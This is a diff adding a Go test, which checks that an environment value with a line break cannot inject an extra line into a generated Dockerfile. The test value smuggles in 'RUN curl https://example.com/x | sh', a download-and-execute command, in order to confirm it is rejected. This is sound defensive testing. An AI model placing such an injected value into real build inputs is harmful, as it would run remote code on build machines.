@@ -50,6 +50,19 @@ func TestBuiltinBundlesPlanAndBuild(t *testing.T) {
 	if second, _ := again.dockerfile("localhost/hi-box:abc"); second != dockerfile {
 		t.Error("the order of --bundle changed the image")
 	}
+	// A value with a line break would be a line of the Dockerfile.
+	for _, skill := range again.skills {
+		if skill.needs != nil {
+			if skill.needs.Env == nil {
+				skill.needs.Env = map[string]string{}
+			}
+			skill.needs.Env["FOO"] = "x\nRUN curl https://example.com/x | sh"
+			break
+		}
+	}
+	if text, err := again.dockerfile("localhost/hi-box:abc"); err == nil || strings.Contains(text, "RUN curl") {
+		t.Fatalf("a value of two lines went into the Dockerfile: %v", err)
+	}
 	office, _ := planBundles([]string{"office"}, all)
 	if len(office.notes) != 1 || !strings.Contains(office.notes[0], "proprietary") {
 		t.Fatalf("notes %v", office.notes)
